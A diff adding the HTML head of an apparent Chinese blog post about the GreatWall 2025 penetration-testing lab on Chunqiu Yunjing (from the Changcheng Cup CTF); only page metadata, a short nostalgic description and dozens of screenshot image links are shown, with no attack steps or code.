@@ -1,0 +1,1422 @@
+
+
+<!DOCTYPE html>
+<html lang="zh-CN" data-default-color-scheme=auto>
+
+
+
+<head>
+  <meta charset="UTF-8">
+
+  <link rel="apple-touch-icon" sizes="76x76" href="/img/fufu.png">
+  <link rel="icon" href="/img/fufu.png">
+  
+
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=5.0, shrink-to-fit=no">
+  <meta http-equiv="x-ua-compatible" content="ie=edge">
+  
+  <meta name="theme-color" content="#2f4154">
+  <meta name="author" content="Meiyouqian">
+  <meta name="keywords" content="CTF,电子取证,Web安全,Pwn,Reverse,Writeup,Hexo">
+  
+    <meta name="description" content="买了春秋云镜一直不用似乎有点浪费吧，还是用一些看看 到处逛了逛发现多维很有意思，什么都能玩一会儿 于是就看见了这一套GreatWall2025，其实是去年的京津冀蒙的长城杯的渗透题，突然意识到这个应该是我第一个参加的CTF线下赛，可惜当年我什么都不会，完全没有做出来，被学长带飞了，现在再看看倒也别有一番感触 （好多章啊   靶标介绍：  本场景以内网常见服务为基础，构造了一套办公网络环境，你现">
+<meta property="og:type" content="article">
+<meta property="og:title" content="2025第五届京津冀蒙_长城杯_渗透部分—春秋云镜GreatWall_2025">
+<meta property="og:url" content="https://mei-you-qian.github.io/2026/12/02/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/index.html">
+<meta property="og:site_name" content="玫幽倩的小博客">
+<meta property="og:description" content="买了春秋云镜一直不用似乎有点浪费吧，还是用一些看看 到处逛了逛发现多维很有意思，什么都能玩一会儿 于是就看见了这一套GreatWall2025，其实是去年的京津冀蒙的长城杯的渗透题，突然意识到这个应该是我第一个参加的CTF线下赛，可惜当年我什么都不会，完全没有做出来，被学长带飞了，现在再看看倒也别有一番感触 （好多章啊   靶标介绍：  本场景以内网常见服务为基础，构造了一套办公网络环境，你现">
+<meta property="og:locale" content="zh_CN">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1794192278129-e9a04258-b7d6-4d25-8807-e04b76f067ca.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795156379994-ed043754-7525-4210-afb6-5c9497c59ad6.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796198798007-e749b7ba-fe05-4625-ae48-92944840ab32.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795672326225-f8a221bc-e780-47ed-9bfb-8afef9ca86b2.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795763856763-654c6628-cfa1-4e31-b0ec-18e2f32d7de4.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795763877126-cf9fa100-6745-4c37-843e-06f00f871a78.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795673414756-c86b3339-2198-493d-8cb9-d02b859bbf9d.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795763893194-166b2094-84cf-4dea-be3d-aa9401850cf3.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795660150878-49ef4f2a-eaa8-47c1-86c3-153cc13ddb1c.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795673319176-fd85ade2-2da9-466d-8b45-b4321d900011.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795763917450-fec975f2-aff7-4c9c-9493-9b738f09e8cd.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795763963177-171e5839-b598-42aa-923b-86a4f1fc26d8.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795764029561-694a9125-33b2-4100-9b07-c7e8e8f1f478.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795675605706-c35ed505-2210-4405-a422-6971f0da80c2.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795764037854-671c2393-002b-46b2-932a-1a04cb52b11a.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795764062855-00b981e2-0aba-4e97-b028-6a44f3ada4bc.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795764102627-c9b9dffe-9384-4c4d-9850-72fc7bd5f164.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795699603063-76967993-0cba-46a7-82d5-eb080ad24601.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795750311887-ca43db85-ec09-4e96-a798-787fdaa33f4b.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795750353180-823bd204-81b0-4e22-8267-20aaafb54fa8.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795750378720-53106935-12a3-413b-82ab-b214d02319b4.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795750450537-9fb0614e-cc1e-4f88-bb42-96f500caca4a.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795750925154-6d700fd2-9ac5-405a-8557-4b0fa71ab47d.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795750580241-8dacf1b4-5f57-4877-a9c3-e71a4fd501c0.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795758769649-406d5d4a-e377-454c-8fbd-584f15ef819d.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795761646815-3970bca4-bdd6-49ce-bfb2-a24299a2e280.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795761625331-583fd2b1-dbc0-484f-9e77-ce0681d05a64.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795761869669-f3a5a746-b664-4832-b26f-aed743dcdcfc.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795761916744-a190c78c-0916-4427-a4e4-91ac64aaa92c.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795762246223-da0c6fb4-e432-4b36-a172-f59a90aa1e0e.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795763682054-db2e63b0-37fa-4578-b31d-721d2260c3b4.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795763649522-aa516ed5-cca1-403e-a2c9-7b102dc8d908.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795764237874-438e256c-5cec-447a-b826-b52aea4545e9.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795765256997-ce1ac11d-ba68-402e-b331-c70e26c401d6.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1795765362631-7514503f-2c27-41bd-9eb2-1e77db5fcc69.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796177452538-ac180d24-6dc0-4c9e-bcad-cb6862cedb5f.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796178129090-ece42f34-9357-4542-9439-9277659c009b.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796178376570-2f2cda61-1fdc-4669-84be-d67c858896e1.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796178438362-cb4f7fda-b4a1-47cb-af19-69fe4eed5fe9.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796180316189-6441da30-6843-43cf-b38e-7a4d63b08803.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796180377076-5841b1ee-59c1-4c01-ab15-6ccef49737e4.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796180546836-e7b6d1ed-2ca2-4e8b-9206-b1c2f0e8d566.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796180575564-901095b8-928b-4548-bb36-3064963d104f.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796195543127-0af31be1-7c69-4fb2-be0c-73382a3ed23c.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796196041502-00455ee1-a742-498c-8bd6-a952ba466a88.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796199989320-c57b5db9-2cc9-433e-bb16-6770e795225b.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796200136632-ec27c7f4-0b4a-4ca2-87af-c3760821ef5e.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796201218040-dd0d0353-39eb-45ef-ab99-cdfc0bc88c95.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796201297774-56d73b0b-6757-40d4-96f0-743d86fdb8b8.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796201541609-97cabdbc-e026-4cac-8fb7-0c3a1f2ce8b7.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796201575723-c8aa90bd-c7d1-4f5b-bb4a-07d79881490a.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796201629265-c1385e66-cc1c-4b9b-a0df-fb7ec671ca37.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796201935291-bfc401f5-b09d-40ad-8939-301ad338e6e9.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796211128342-fcad2170-1f2e-4115-a532-d02eec822d3f.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796211151696-8678d77e-98a6-407f-a8cf-28146976726d.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796211165819-d1f68f79-1026-4b7f-89e6-f15f1d255263.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796211647099-71195da8-fe89-413f-97df-2000946129e1.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796213134529-6c5f9454-264b-4279-bac0-7aa9ecb0050c.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796213146183-85e49c9c-2bf4-4682-a8d2-4e5bcebc2f0a.png">
+<meta property="og:image" content="https://mei-you-qian.github.io/2025%E7%AC%AC%E4%BA%94%E5%B1%8A%E4%BA%AC%E6%B4%A5%E5%86%80%E8%92%99_%E9%95%BF%E5%9F%8E%E6%9D%AF_%E6%B8%97%E9%80%8F%E9%83%A8%E5%88%86%E2%80%94%E6%98%A5%E7%A7%8B%E4%BA%91%E9%95%9CGreatWall_2025/1796213332750-7429ea10-f93e-4713-af13-c194eb8779fa.png">
